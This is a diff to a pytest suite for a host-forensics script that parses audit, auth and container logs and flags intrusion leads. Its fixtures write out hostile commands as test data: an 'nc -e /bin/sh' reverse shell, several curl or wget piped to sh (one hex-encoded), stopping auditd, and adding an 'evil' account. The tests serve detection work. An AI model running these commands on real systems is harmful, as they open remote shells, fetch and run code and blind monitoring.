@@ -36,12 +36,13 @@ class TestTheAuditLog:
         assert said["ts"] == "2026-05-02T09:59:50Z" and "uid 1000: " in said["evidence"][0] and "/var/log/audit/audit.log line 2" in said["evidence"][0]
         assert h["command_count"] == 2 and any(p["value"] == "203.0.113.45" for p in h["points"]) and [r for r in h["records"] if r[1] == "ls -la" and r[3]]
 
-    def test_a_service_and_a_number_that_belongs_to_another_call(self, tmp_path):
+    @pytest.mark.parametrize("enriched", [False, True])
+    def test_a_service_and_a_number_that_belongs_to_another_call(self, tmp_path, enriched):
         lines = ran("bash", "-c", "nc -e /bin/sh 203.0.113.9 1", auid="4294967295")
         lines[1] = lines[1].replace(":5)", ":7)")              # its SYSCALL record is missing
-        h = host(tmp_path, picked([*lines, *ran("bash", "-c", "nc -e /bin/sh 203.0.113.9 2", auid="4294967295", serial=8)]))
+        h = host(tmp_path, picked([*lines, *ran("bash", "-c", "nc -e /bin/sh 203.0.113.9 2", auid="4294967295", serial=8)][:1] + [x + ("\x1dARCH=x86_64 AUID=\"unset\"" if enriched and "SYSCALL" in x else "") for x in [*lines, *ran("bash", "-c", "nc -e /bin/sh 203.0.113.9 2", auid="4294967295", serial=8)]][1:]))
         said, = [i for i in h["leads"] if i["kind"] == "remote shell"]
-        assert len(said["evidence"]) == 2 and all("a service: " in e for e in said["evidence"])
+        assert len(said["evidence"]) == 2 and "an account not known: " in said["evidence"][0] and "a service: " in said["evidence"][1]
 
     def test_a_secret_in_a_command_is_not_shown(self, tmp_path):
         h = host(tmp_path, picked(ran("sh", "-c", "curl -u admin:hunter2 http://203.0.113.45/a | sh")))
@@ -51,6 +52,24 @@ class TestTheAuditLog:
         a, b = "curl http://203.0.113.45".encode().hex().upper(), "/a | sh".encode().hex().upper()
         h = host(tmp_path, picked([audit("EXECVE", f'argc=3 a0="sh" a1="-c" a2_len=62 a2[0]={a} a2[1]={b}')]))
         assert "download and run" in {i["kind"] for i in h["leads"]}
+
+    def test_a_command_in_several_records_with_one_number(self, tmp_path):
+        h = host(tmp_path, picked([ran("x", serial=9)[0], audit("EXECVE", f'argc=3 a0="sh" a1="-c" a2[0]={"curl http://203.0.113.45".encode().hex().upper()}', serial=9), audit("EXECVE", f"a2[1]={'/a | sh'.encode().hex().upper()}", serial=9)]))
+        assert "download and run" in {i["kind"] for i in h["leads"]} and h["command_count"] == 1
+
+    @pytest.mark.parametrize("words", [("grep", "-r", "curl http://x.example | sh", "/srv"), ("sh", "-c", "grep x /srv", "wget http://x.example | sh"), ("logger", "-c", "curl http://x.example | sh")])
+    def test_a_word_that_no_shell_gets_is_no_command(self, tmp_path, words):
+        assert not host(tmp_path, picked(ran(*words)))["leads"]
+
+    def test_a_program_that_did_not_start_is_said(self, tmp_path):
+        h = host(tmp_path, picked(ran("sh", "-c", "curl http://203.0.113.45/a | sh", more="success=no")))
+        assert "It did not start" in h["leads"][0]["statement"] and "(it did not start)" in h["leads"][0]["evidence"][0] and not h["points"]
+
+    def test_keys_that_sshd_did_not_take_are_no_guessing(self, tmp_path):
+        """An agent with five keys, twice a day: sshd writes each key it refuses to the audit log, and nothing of it to auth.log."""
+        lines = [login("203.0.113.7", False, 1777715000 + 61 * n) for n in range(12)] + [login("203.0.113.7", True)]
+        h = host(tmp_path, picked(lines), ("file:/var/log/auth.log", "read", "", b"2026-05-02T09:59:50+00:00 web-9 sshd[7]: Accepted publickey for bob from 203.0.113.7 port 4 ssh2\n"))
+        assert "guessed login" not in {i["kind"] for i in h["leads"]}
 
     def test_logins_and_the_names_of_refused_ones(self, tmp_path):
         lines = [login("203.0.113.7", False, 1777715000 + 61 * n, 'acct="hunter2"') for n in range(12)] + [login("203.0.113.7", True, 1777715990, "id=1000")]
@@ -64,15 +83,18 @@ class TestTheAuditLog:
         h = host(tmp_path, picked(refused), ("file:/var/log/auth.log", "read", "", text.encode()))
         assert "guessed login" not in {i["kind"] for i in h["leads"]}              # 6 and 6 are the same 6
 
-    def test_sudo_and_accounts_count_only_when_no_text_log_has_them(self, tmp_path):
+    def test_sudo_and_accounts_count_once_and_an_emptied_text_log_hides_nothing(self, tmp_path):
         lines = [audit("USER_CMD", f"pid=1 uid=1000 auid=1000 ses=1 msg='cwd=\"/\" cmd={b'systemctl stop auditd'.hex().upper()} exe=\"/usr/bin/sudo\" terminal=pts/0 res=success'"),
                  audit("ADD_USER", "pid=1 uid=0 auid=1000 ses=1 msg='op=add-user acct=\"evil\" exe=\"/usr/sbin/useradd\" hostname=? addr=? terminal=pts/0 res=success'")]
         alone = host(tmp_path, picked(lines))
         assert {"watchers off", "accounts"} <= {i["kind"] for i in alone["leads"]} and "account evil was created, by uid 1000" in str(alone["changes"])
-        both = host(tmp_path, picked(lines), ("file:/var/log/auth.log", "read", "", b"2026-05-02T09:59:50+00:00 web-9 sudo[7]:   bob : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/ls\n"))
-        assert not {"watchers off", "accounts"} & {i["kind"] for i in both["leads"]}
+        both = host(tmp_path, picked(lines), ("file:/var/log/auth.log", "read", "", b"2026-05-02T09:59:50+00:00 web-9 sudo[7]:   bob : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/systemctl stop auditd\n2026-05-02T09:59:51+00:00 web-9 useradd[7]: new user: name=evil, UID=1009, GID=1009\n"))
+        assert len([i for i in both["leads"] if i["kind"] == "watchers off"]) == 1 and "1 command(s)" in str(both["leads"]) and len(both["changes"]) == 1
+        for text in (b"", b"2026-05-03T09:59:50+00:00 web-9 sudo[7]:   bob : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/ls\n"):
+            less = host(tmp_path, picked(lines), ("file:/var/log/auth.log", "read", "", text))
+            assert {"watchers off", "accounts"} <= {i["kind"] for i in less["leads"]} and any("in the audit log and not in the text log" in n for n in less["notes"])
 
-    @pytest.mark.parametrize("line, says", [(audit("CONFIG_CHANGE", "op=set audit_enabled=0 old=1 auid=1000 ses=3 res=1"), "Auditing was switched off by uid 1000"), (audit("MAC_STATUS", "enforcing=0 old_enforcing=1 auid=0 ses=3 enabled=1 old-enabled=1 lsm=selinux res=1"), "SELinux was told to stop enforcing by uid 0")])
+    @pytest.mark.parametrize("line, says", [(audit("CONFIG_CHANGE", "op=set audit_enabled=0 old=1 auid=1000 ses=3 res=1"), "Auditing was switched off by uid 1000"), (audit("CONFIG_CHANGE", "op=set audit_enabled=0 old=1 auid=1000 ses=3 res=1\x1dAUID=\"bob\""), "Auditing was switched off by bob"), (audit("MAC_STATUS", "enforcing=0 old_enforcing=1 auid=0 ses=3 enabled=1 old-enabled=1 lsm=selinux res=1"), "SELinux was told to stop enforcing by uid 0")])
     def test_watching_was_switched_off(self, tmp_path, line, says):
         said, = [i for i in host(tmp_path, picked([line]))["leads"] if i["kind"] == "watchers off"]
         assert says in said["statement"] and said["ts"] == "2026-05-02T09:59:50Z" and said["technique"] == ""
@@ -97,6 +119,13 @@ class TestTheAuditLog:
 
     def test_a_folder_that_may_not_be_read_is_said(self, tmp_path):
         assert any("/var/log/audit: it may not be read" in n for n in host(tmp_path, ("picked:/var/log/audit", "denied", "it may not be read", ""))["notes"])
+
+
+    def test_a_long_log_is_read_in_a_moment(self, tmp_path):
+        import time
+        lines = [x for n in range(20000) for x in ran("ssh", f"web-{n % 50}", serial=n + 10)]
+        began = time.monotonic()
+        assert host(tmp_path, picked(lines))["command_count"] == 20000 and time.monotonic() - began < 15
 
 
 class TestTheMessagesLog:
@@ -137,13 +166,20 @@ class TestContainers:
         assert "x (10), account 0, in the container web, started" in h["leads"][0]["statement"] and len(h["leads"]) == 1
         assert "Containers with a running program: front in shop/web-1, web." in h["live"]["facts"] and h["live"]["containers"][0]["image"] == "nginx:1.27"
 
-    @pytest.mark.parametrize("line, says", [("privileged yes", "it may do everything"), ("host /:/", "the host's / is in it"), ("host /var/run/docker.sock:/", "the host's /var/run/docker.sock is in it"), ("sees every process", "it sees the host's processes")])
+    @pytest.mark.parametrize("line, says", [("privileged yes", "it may do everything"), ("host true /", "the host's / is in it"), ("host false /var/run/docker.sock", "the host's /var/run/docker.sock is in it"), ("may ALL", "the kernel right ALL")])
     def test_the_hosts_own_rights_are_a_lead(self, tmp_path, line, says):
         said, = host(tmp_path, ("live:containers", "read", "", self.TEXT + line))["leads"]
         assert says in said["statement"] and "The container web from the image nginx:1.27" in said["statement"] and said["ts"] == "2026-05-01T08:00:00Z"
 
     def test_an_ordinary_container_is_quiet(self, tmp_path):
         assert not host(tmp_path, ("live:containers", "read", "", self.TEXT))["leads"]
+
+    def test_a_monitoring_tool_that_only_reads_is_a_fact(self, tmp_path):
+        h = host(tmp_path, ("live:containers", "read", "", self.TEXT + "sees every process\nhost false /\nhost false /proc"))
+        assert not h["leads"] and any("see more of the host than usual" in f and "web (the host's processes, the host's / is in it, to be read" in f for f in h["live"]["facts"])
+
+    def test_rights_that_were_not_read_are_said(self, tmp_path):
+        assert any("Podman or Kubernetes were given the host's rights was not read: db" in n for n in host(tmp_path, ("live:containers", "read", "", f"podman {POD} db"))["notes"])
 
 
 class TestPackages:
@@ -160,6 +196,8 @@ class TestPackages:
 
     def test_not_done_and_not_finished_are_said(self, tmp_path):
         assert any("did not get to its end" in n for n in self.check(tmp_path, "??5??????   /usr/bin/ls")["notes"])
+        broken = self.check(tmp_path, "error dpkg: unrecoverable fatal error, aborting:")
+        assert any("unrecoverable" in n for n in broken["notes"]) and not any("differ from their package" in f for f in broken["live"]["facts"])
         assert any("were not checked: the rpm of this system writes" in n for n in self.check(tmp_path, "", "the rpm of this system writes", "absent")["notes"])
         quiet = self.check(tmp_path, "", "it was not asked for", "skipped")
         assert not any("package" in x for x in quiet["notes"] + quiet["live"]["facts"])
@@ -174,25 +212,38 @@ class TestTheScriptItself:
     @pytest.mark.parametrize("shell", SHELLS)
     def test_only_the_lines_that_are_read_leave(self, tmp_path, shell):
         log = tmp_path / "audit.log"
-        log.write_text("\n".join([audit("TTY", "tty pid=1 data=SECRET1"), *ran("ls"), audit("SYSCALL", "syscall=2 SECRET2", serial=9), audit("PATH", 'name="SECRET3"', serial=9), login("203.0.113.7", True), audit("TTY", "tty data=SECRET4")]))
+        log.write_text("\n".join([audit("TTY", "tty pid=1 data=SECRET1"), *ran("ls"), audit("SYSCALL", "syscall=2 SECRET2", serial=9), audit("PATH", 'name="SECRET3"', serial=9), login("203.0.113.7", True).replace(":1)", ":3)"), audit("TTY", "tty data=SECRET4")]))
         out = self.run(f"echo {log} | picked audit", shell)
-        assert "SECRET" not in out and re.findall(r"^\|(\d+):type=(\w+)", out, re.M) == [("1", "TTY"), ("2", "SYSCALL"), ("3", "EXECVE"), ("6", "USER_LOGIN"), ("7", "TTY")] and out.rstrip().endswith("E read")
+        assert "SECRET" not in out and re.findall(r"^\|(\d+):type=(\w+)", out, re.M) == [("1", "REACH"), ("2", "SYSCALL"), ("3", "EXECVE"), ("6", "USER_LOGIN"), ("7", "REACH")] and out.rstrip().endswith("E read")
         words = tmp_path / "messages.gz"
-        subprocess.run(["gzip", "-c"], input=b"May  2 09:59:50 web-9 app[1]: password=SECRET\nMay  2 09:59:50 web-9 sshd[1]: Accepted x\n", stdout=words.open("wb"), check=True)
+        subprocess.run(["gzip", "-c"], input=b"May  2 09:59:50 web-9 app[1]: bob passwd: SECRET su: SECRET\nMay  2 09:59:50 web-9 sshd[1]: Accepted x\n", stdout=words.open("wb"), check=True)
         out = self.run(f"echo {words} | picked auth", shell)
         assert "SECRET" not in out and "|2:May  2 09:59:50 web-9 sshd[1]: Accepted x" in out
+
+    @pytest.mark.parametrize("shell", SHELLS)
+    def test_a_cut_a_break_and_a_link_are_said(self, tmp_path, shell):
+        import gzip
+        whole = gzip.compress("\n".join(login("203.0.113.7", True, 1777715000 + n) for n in range(3000)).encode())
+        (tmp_path / "audit.log.1.gz").write_bytes(whole[:len(whole) // 2])
+        (tmp_path / "audit.log.2.gz").write_bytes(whole)
+        (tmp_path / "audit.log").symlink_to("/dev/null")
+        out = self.run(f"MOST=5000; for f in {tmp_path}/audit.log {tmp_path}/audit.log.1.gz {tmp_path}/audit.log.2.gz; do echo $f; done | picked audit", shell)
+        ends = re.findall(r"^E (.*)$", out, re.M)
+        assert ends[0].startswith("link") and all(e.startswith("partial the newest 5000 of") for e in ends[1:]) and len(ends) == 3
+        out = self.run(f"echo {tmp_path}/audit.log.1.gz | picked audit", shell)
+        assert "E partial it could not be read to its end" in out
 
     @pytest.mark.parametrize("shell", SHELLS)
     def test_a_containers_settings_stay_on_the_host(self, tmp_path, shell):
         d = tmp_path / "containers" / BOX
         d.mkdir(parents=True)
-        (d / "config.v2.json").write_text('{"State":{"Running":true,"StartedAt":"2026-05-01T08:00:00.5Z"},"Config":{"Hostname":"x","Env":["DB_PASSWORD=SECRET","A=\\"Name\\":\\"/no"],"Image":"nginx:1.27","Labels":{}},"Image":"sha256:00","Name":"/web","MountPoints":{"/x":{"Name":"vol"}}}')
-        (d / "hostconfig.json").write_text('{"Binds":["/:/host:ro","/srv:/srv"],"Privileged":true,"PidMode":""}')
+        (d / "config.v2.json").write_text('{"State":{"Running":true,"StartedAt":"2026-05-01T08:00:00.5Z"},"Config":{"Hostname":"x","Env":["DB_PASSWORD=SECRET","A=\\"Name\\":\\"/no"],"Image":"nginx:1.27","Labels":{"Image":"sham:1"}},"Image":"sha256:00","Name":"/web","MountPoints":{"/host":{"Source":"/","Destination":"/host","RW":false,"Name":"vol"},"/e":{"Source":"/etc/","Destination":"/e","RW":true},"/s":{"Source":"/srv","Destination":"/s","RW":true}}}')
+        (d / "hostconfig.json").write_text('{"Binds":["/:/host:ro","/srv:/srv"],"Privileged":true,"CapAdd":["ALL","NET_ADMIN"],"PidMode":""}')
         code = CODE.replace("root=${root:-/var/lib/docker}", f"root={tmp_path}")
         body = code[:code.index("\nmain() {")] + "\ncontainers"
         out = subprocess.run([shell, *(["sh"] if shell == "busybox" else []), "-s"], input=body.encode(), capture_output=True, timeout=60).stdout.decode()
         assert "SECRET" not in out and "vol" not in out
-        assert [x.strip() for x in out.splitlines()[:7]] == [f"box docker {BOX}", "name /web", "image nginx:1.27", "started 2026-05-01T08:00:00.5Z", "running yes", "privileged yes", "host /:/host"]
+        assert [x.strip() for x in out.splitlines()[:9]] == [f"box docker {BOX}", "name /web", "image nginx:1.27", "started 2026-05-01T08:00:00.5Z", "running yes", "privileged yes", "may ALL", "host false /", "host true /etc"]
 
 
 assert HOST
